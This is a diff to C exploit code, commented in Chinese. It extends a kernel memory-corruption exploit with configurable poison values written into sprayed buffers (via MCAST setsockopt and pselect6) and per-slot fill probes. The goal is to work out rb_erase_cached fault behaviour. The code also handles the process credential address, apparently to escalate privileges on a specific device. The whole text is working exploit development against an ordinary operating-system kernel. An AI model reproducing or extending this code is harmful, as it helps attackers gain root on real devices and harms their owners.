@@ -2879,9 +2879,19 @@ static void stamp_waiter(void)
                  *   +0x174 ldr x11,[x8,#16]  ⇒ **读 0xdead0010**（WnR=0）
                  * ⇒ 唯一签名：pc=rb_erase_cached+0x174, fault=00000000dead0010, WnR=0
                  * 若只看到 +0x80/+0x88（WnR=1）⇒ 说明 rb_left 未被写成 0 ⇒ 印章没覆盖 buf+0x90。*/
-                *(uint64_t *)(buf + 0x80) = 0xdead0000ULL;   /* pc（已对齐）*/
+                /* ★A681: 允许给 MCAST(buf) 通道一个可配毒值，用于与 _hb 通道做双毒值判别 */
+                *(uint64_t *)(buf + 0x80) = getenv("G12_BUF_PC")
+                    ? (uint64_t)strtoull(getenv("G12_BUF_PC"), NULL, 0) : 0xdead0000ULL;
                 *(uint64_t *)(buf + 0x88) = 0;               /* rb_right = 0 */
                 *(uint64_t *)(buf + 0x90) = 0;               /* rb_left  = 0 → leaf 分支 */
+                if (getenv("G12_FILLPROBE")) {   /* ★A681: buf 通道逐槽唯一毒值（0xdead1000+8k）*/
+                    int _k; for (_k = 0; _k < 17; _k++) {
+                        if (_k == 1) continue;   /* ★A682: buf+0x88 是 MCAST 的 family/gf_fmode 字段，
+                                                  *   毒化它会让 setsockopt 校验失败 ⇒ 整条盖章不发生（实测 fault 全 0）*/
+                        *(uint64_t *)(buf + 0x80 + 8 * _k) = 0xdead1000ULL + (uint64_t)(8 * _k);
+                    }
+                    mark("fillprobe-buf 0xdead1000+8k @buf+0x80");
+                }
                 mark("leafprobe pc=0xdead0000 rbL=rbR=0");
             } else if (getenv("G12_LEAFZERO2") && g_my_cred) {
                 /* ★A677 参考实现(xiaobright/ghostlock-hlk-al00 EXPLOIT.md)的 write 变体表：
@@ -3201,7 +3211,11 @@ static void stamp_waiter(void)
             *(uint64_t *)(_hb + 0x10) = 0;      /* waiter.rb_right = 0 */
             *(uint64_t *)(_hb + 0x18) = 0;      /* waiter.rb_left  = 0 ⇒ +0x168 leaf 分支 */
             { char _mb[128]; snprintf(_mb, sizeof _mb, "lz2-hb pc=%llx cred=%llx (leaf: *(pc+8)=0)",
-                (unsigned long long)_pcv, (unsigned long long)g_my_cred); mark(_mb); }
+                (unsigned long long)_pcv, (unsigned long long)g_my_cred); mark(_mb); }    if (getenv("G12_FILLPROBE_HB")) {   /* ★A681: _hb 通道逐槽唯一毒值（0xdead2000+8k）*/
+                int _k2; for (_k2 = 0; _k2 < 15; _k2++)
+                    *(uint64_t *)(_hb + 8 * _k2) = 0xdead2000ULL + (uint64_t)(8 * _k2);
+                mark("fillprobe-hb 0xdead2000+8k @_hb+0");
+            }
         }
         { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
           long _rp = syscall(SYS_pselect6, 320, _hb, _hb + _sz3, _hb + 2 * _sz3, &_tv, (void *)0);
